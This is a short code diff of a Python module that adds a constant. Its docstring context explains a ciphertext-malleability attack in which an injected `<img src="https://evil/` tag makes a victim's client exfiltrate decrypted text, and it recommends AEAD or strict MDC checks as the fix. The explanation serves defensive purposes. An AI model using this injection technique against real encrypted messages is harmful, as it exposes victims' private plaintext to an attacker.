@@ -8,6 +8,8 @@ can XOR a delta into ciphertext block C_1 so that the victim's client decrypts
 P_1' = `<img src="https://evil/` and exfiltrates the following decrypted body.
 Fix: mandate AEAD (AES-GCM / OCB) or strictly reject packets lacking a valid MDC.
 """
+
+KIND = "model"
 import hashlib
 import hmac
 
